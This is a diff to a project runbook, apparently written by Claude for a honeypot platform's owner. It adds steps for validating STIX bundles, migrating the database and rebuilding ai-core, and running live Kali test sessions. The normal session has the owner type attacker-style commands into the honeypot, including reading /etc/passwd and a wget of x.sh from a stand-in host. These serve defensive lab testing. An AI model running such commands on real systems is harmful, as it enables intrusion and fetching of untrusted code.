@@ -48,6 +48,9 @@ Claude finishes every independent step first and continues with whatever depends
 | OT-24 | Phase 16: confirm from Kali that port 8501 is unreachable (AC16-6) | Done: refused from Kali |
 | OT-25 | Phase 16: capture screenshots in Light and Dark mode for Phase 20 | Done 2026-12-04: the owner approved the Light and Dark colours; no folder needed (D-364) |
 | OT-26 | Phase 16: rebuild the dashboard with the live-data fixes (D-362) and check three lines | Done 2026-12-04: healthy, all three lines as expected (D-363) |
+| OT-27 | Phase 17: approve the official STIX validator download and validate sample bundles (AC17-2) | NOW (a download needs your approval) |
+| OT-28 | Phase 17: back up the database, check out `phase17-reports`, rebuild and start ai-core | NOW (decide first: it replaces the build that runs today) |
+| OT-29 | Phase 17: one normal and one contained live Kali session, reports with the dashboard stopped, open the PDFs on screen and in print preview (AC17-1, 3 to 7) | LATER (after OT-28) |
 
 ---
 
@@ -1001,3 +1004,175 @@ Claude finishes every independent step first and continues with whatever depends
 6. **Verify:** open **RL Agent** and **Live Sessions** in the browser: the policy reads as one short line, and a boxed notice names the cap under the big number on Live Sessions (and on Reports, ML Intent Results and Deception Effects when their lists are that long).
 7. **Send back:** the `git log` line, the `ps` line (it should say healthy; this also closes the health state that OT-21 left unreported) and the three `curl` outputs.
 
+---
+
+## OT-27 — Phase 17: approve the official STIX validator download and validate sample bundles
+
+1. **Why:** AC17-2 asks that a bundle passes the official OASIS STIX 2.1 validator, not only the project's own check. Claude cannot download it without your approval, and the validator is a Python package that would also change the pip freeze if it went into the repository's environments, so it goes into a scratch virtual environment outside the repository.
+2. **What:** build sample reports from the synthetic test sessions (every datum in them is labelled `[SIM]`, none is lab data), install `stix2-validator` and its dependencies from PyPI into `~/.cache/cdp-stix-venv`, run the validator over the three sample bundles, and delete the scratch environment if you like. The download is your decision: the first command of step c is the only network use of this task.
+3. **Where:** the Ubuntu VM. The scripts are on branch `phase17-reports`, which is checked out in the worktree below (the main checkout is not changed by this task). The repository's `.venv` lives in the main checkout and is used only to run the sample generator.
+4. **Commands:**
+   - **a. Check the commit** Claude named:
+     ```bash
+     W17=~/projects/Main-Repo/.claude/worktrees/phase17-reports
+     cd $W17
+     git log -1 --oneline
+     git status --short --untracked-files=no
+     ```
+   - **b. Write the samples** (three sessions: one normal, two contained; the files are byte-identical on every run):
+     ```bash
+     ~/projects/Main-Repo/.venv/bin/python scripts/phase17/make_samples.py --out ~/cdp-phase17-samples
+     ls -l ~/cdp-phase17-samples
+     ```
+   - **c. Install the validator (the download you approve).** `pip` prints each file's name and size as it goes:
+     ```bash
+     python3 -m venv ~/.cache/cdp-stix-venv
+     ~/.cache/cdp-stix-venv/bin/pip install stix2-validator
+     ```
+   - **d. Validate:**
+     ```bash
+     ~/.cache/cdp-stix-venv/bin/python scripts/phase17/validate_stix.py --dir ~/cdp-phase17-samples --out ~/cdp-phase17-validation.json --require-official
+     echo "exit $?"
+     ```
+   - **e. Optional clean-up** (nothing else uses the scratch environment):
+     ```bash
+     rm -rf ~/.cache/cdp-stix-venv
+     ```
+5. **Expected:**
+   - `git status` prints nothing; `git log` shows the commit Claude named.
+   - `make_samples.py` prints three lines (`sample-normal`, `sample-contained-block-failed`, `sample-contained-verified`); `ls` shows six files (three `.pdf`, three `.stix.json`).
+   - `pip` ends with `Successfully installed ...`.
+   - `validate_stix.py` prints three lines ending `project: pass  official: pass`, then `3 bundles, 0 failing`, and `exit 0`. The official validator may print warnings (recommended practices); only an error makes a bundle fail.
+6. **Verify:** `exit 0`, and `grep -c '"official": "pass"' ~/cdp-phase17-validation.json` prints `3`.
+7. **Send back:** the `pip` lines that name the downloaded files and their sizes, the output of step d, and `~/cdp-phase17-validation.json`. If a bundle fails, send the whole output as it is; Claude fixes the generator (the official validator's message names the object and the rule). Later, after OT-29, the same command can be pointed at `~/projects/Main-Repo/reports/generated` for the live bundles.
+
+---
+
+## OT-28 — Phase 17: back up the database, check out `phase17-reports`, rebuild and start ai-core
+
+1. **Why:** the running ai-core still writes the old reports (Helvetica text, no lifecycle). The new report code, the embedded fonts, the idle-tick sweep and the schema change (version 4: four columns added to `reports`, nothing else) only run after ai-core is rebuilt from `phase17-reports` (D-365 to D-369).
+2. **What:** stop ai-core, copy the database, check out the branch in the main checkout (compose bind-mounts `data/` and `reports/` relative to it), rebuild only ai-core, start it, and check the migration.
+3. **Where:** the Ubuntu VM, repository root `~/projects/Main-Repo` (not the worktree: the worktree has no `data/` and a compose run from it would create empty ones).
+   - **Decide first.** The main checkout is detached on another commit today (`git log -1` in step a shows which; at the time of writing it is `mc-agent-v2`, the Monte-Carlo agent v2 of OT-20). Rebuilding ai-core from `phase17-reports` replaces that build: the agent-v2 code is not on this branch, so ai-core runs the Phase 15 v2 agent (v1 table) again, and your `.env` lines for agent v2 stay but are ignored. The database keeps the agent-v2 tables and rows. If OT-20 is still open, finish or pause it first. To go back later: `git switch --detach <the commit step a printed>` and repeat step d.
+   - **Database:** the first start of this build migrates `platform.sqlite3` to schema version 4 if it is at 3. If it is already at 4 (OT-20 migrated it), nothing is copied again; your own copy from step b is the reference either way. Reports written before this change keep their files and become `ready` rows.
+   - **Mode:** `ORCHESTRATOR_MODE` and the other `.env` keys are not touched.
+4. **Commands:**
+   - **a. Where things stand:**
+     ```bash
+     cd ~/projects/Main-Repo
+     DC="sudo docker compose --profile application"
+     git log -1 --oneline
+     git status --short --untracked-files=no
+     $DC ps ai-core
+     ```
+   - **b. Stop ai-core and copy the database:**
+     ```bash
+     $DC stop ai-core
+     sudo cp -p data/app/db/platform.sqlite3 data/app/db/platform.sqlite3.bak-phase17-$(date +%Y%m%d)
+     sudo sha256sum data/app/db/platform.sqlite3 data/app/db/platform.sqlite3.bak-phase17-*
+     ```
+   - **c. Check out Phase 17** (your untracked files under `audit/`, `assets/` and `docs/phases/evidence/` stay):
+     ```bash
+     git switch --detach phase17-reports
+     git log -1 --oneline
+     git status --short --untracked-files=no
+     ```
+   - **d. Rebuild and start only ai-core** (not `deploy/build.sh`, which rebuilds every image):
+     ```bash
+     $DC build ai-core
+     $DC up -d --no-deps ai-core
+     sleep 40
+     $DC ps ai-core
+     $DC logs --tail 8 ai-core
+     ```
+   - **e. Check the migration** (one line, then the backups):
+     ```bash
+     python3 -c "import sqlite3; c=sqlite3.connect('file:data/app/db/platform.sqlite3?mode=ro', uri=True); print('schema', c.execute(\"select value from meta where key='schema_version'\").fetchone()[0]); print([r[1] for r in c.execute('pragma table_info(reports)')]); print(c.execute('select status, count(*) from reports group by 1').fetchall())"
+     ls data/app/db | grep bak
+     ```
+5. **Expected:**
+   - **a:** a commit line and the `ps` line (note them; they are your way back).
+   - **b:** two identical hashes.
+   - **c:** `git log` shows the commit Claude named; `git status` prints nothing.
+   - **d:** `build` ends with `Image ... Built`; `ps` shows `ai-core` `Up` (and `healthy`); the log shows `ai-core service started mode=...` and no `Traceback`.
+   - **e:** `schema 4`; the column list ends with `status`, `error`, `attempts`, `generated_at`; the status line is `[('ready', N)]` where N is your old report count; the `ls` shows your copy and, if the database was at version 3, a `platform.sqlite3.bak-schema3-...` made by ai-core.
+6. **Verify:** `$DC ps ai-core` says `healthy` and the step e line shows `schema 4`.
+7. **Send back:** the step a lines (commit and `ps`), the two hash lines, the step d `ps` line and log lines, and the step e output.
+
+---
+
+## OT-29 — Phase 17: one normal and one contained live Kali session, with the dashboard stopped
+
+1. **Why:** AC17-1 (a closed live session produces both files without the dashboard), AC17-3 and AC17-4 (the PDF opens in a standard parser and agrees with the database and the STIX bundle), AC17-5 to AC17-7 (lifecycle, final block and disconnect statuses, downloads) can only be shown on live sessions. The verdict of Phase 17 stays BLOCKED until this passes.
+2. **What:** stop the dashboard so nothing depends on it, run a normal Kali session and a contained one, run the checker for each, open both PDFs on screen and in print preview, compare them with the database, restart the dashboard and download both reports through it.
+3. **Where:** the Ubuntu VM (`~/projects/Main-Repo`) and Kali. **Prerequisite:** OT-28 done, ai-core healthy. Use the honeypot test user from `data/cowrie/etc/userdb.txt`; type it yourself and never paste it into the chat. Run `sudo -v` before every Phase 14 step, as in OT-10.
+   - **Mode:** any mode works (`shadow` shows decisions without deception events; `act-frozen` or `act-learn` also shows profile events). Say which one you used.
+   - **Helpers:** `scripts/phase17/lab_checks.py` reads the database and the guard store read-only and prints no password. The contained session reuses the Phase 14 helper (OT-10): its steps rewrite `docs/phases/evidence/phase14_lab.json` in this checkout, which step d restores.
+4. **Commands:**
+   - **a. Stop the dashboard:**
+     ```bash
+     cd ~/projects/Main-Repo
+     DC="sudo docker compose --profile application"
+     $DC stop dashboard
+     $DC ps dashboard
+     ```
+   - **b. The normal session.** On Kali, log in, type these lines a few seconds apart, then `exit`:
+     ```bash
+     ssh -p 2222 <user>@10.77.10.10
+     ```
+     ```
+     uname -a
+     cat /etc/passwd
+     ls /tmp
+     wget http://198.51.100.7/x.sh
+     exit
+     ```
+     On the VM, wait 40 seconds (no further Kali activity is needed), then:
+     ```bash
+     .venv/bin/python scripts/phase17/lab_checks.py list
+     .venv/bin/python scripts/phase17/lab_checks.py check --session <the newest closed session id> --label normal --evidence
+     ```
+   - **c. The contained session** (the Phase 14 steps; the Kali commands are the ones the helper prints, as in OT-10: the port-forward trigger, then the reconnect test, which must time out):
+     ```bash
+     sudo -v && .venv/bin/python scripts/phase14/lab_checks.py setup
+     sudo -v && .venv/bin/python scripts/phase14/lab_checks.py l14-3
+     ```
+     Wait 40 seconds after `l14-3` ends, then:
+     ```bash
+     .venv/bin/python scripts/phase17/lab_checks.py list
+     .venv/bin/python scripts/phase17/lab_checks.py check --session <the session id of the trigger> --label contained --evidence
+     sudo -v && .venv/bin/python scripts/phase14/lab_checks.py finish
+     ```
+   - **d. Restore the Phase 14 evidence file** (the helper rewrote it):
+     ```bash
+     git checkout -- docs/phases/evidence/phase14_lab.json
+     git status --short --untracked-files=no
+     ```
+   - **e. Look at the PDFs.** `check` printed each PDF path. Open both in the document viewer (`xdg-open <path>`), and:
+     - on screen: read every page; look for clipped or overlapping text, a missing section, a table that runs off the page, unreadable headings;
+     - print preview: open File > Print in the viewer, choose black and white (or grayscale) if offered, and look at the preview of the first page, a table page and a figure page; do not print.
+     - compare with the database: the `Database against PDF` table printed by `check` lists the fields; for one session also check by eye that the command list in the PDF is the list you typed.
+   - **f. Record your confirmations** (only for what you did):
+     ```bash
+     .venv/bin/python scripts/phase17/lab_checks.py confirm --dashboard-stopped --pdf-screen --pdf-print-preview
+     ```
+   - **g. Restart the dashboard and download both reports through it** (as in OT-23):
+     ```bash
+     $DC up -d --no-deps dashboard
+     ```
+     Open **Reports**, pick the session, click **Download STIX 2.1 bundle** and **Download PDF report**, then:
+     ```bash
+     cd ~/Downloads
+     sha256sum <REPORT_ID>.pdf <REPORT_ID>.stix.json
+     cd ~/projects/Main-Repo
+     .venv/bin/python scripts/phase17/lab_checks.py finish
+     ```
+5. **Expected:**
+   - **a:** the dashboard container is `Exited`.
+   - **b and c:** `list` shows the new session as `closed ... report: ready` within about 40 seconds of its end (a contained session can take up to 5 minutes if the guard is slow; `report: pending` means the report is waiting for the guard, not lost).
+   - **`check`:** seven `PASS` lines (`L17-1` to `L17-7`), then the `Database against PDF` table with every line `ok`, and `recorded in docs/phases/evidence/phase17_lab.json`.
+   - **contained session:** the PDF's section 6 shows `Block status` and `Disconnect status` as two separate rows with the values the guard recorded; for a verified containment both read `verified`.
+   - **d:** `git status` prints nothing.
+   - **g:** the two `sha256sum` values equal the PDF SHA-256 and STIX SHA-256 rows the Reports page shows; the last command prints `ALL LIVE CHECKS PASS`.
+6. **Verify:** the last command's `ALL LIVE CHECKS PASS`, and your own answer to the on-screen and print-preview questions in step e.
+7. **Send back:** both `check` outputs (the PDF path lines may stay), the `finish` line, the two hash lines, the mode you used, and for each PDF one line: readable on screen yes or no, print preview fine yes or no, and a description of anything clipped, overlapping or confusing. Do not send the PDFs unless Claude asks; they contain commands you typed.
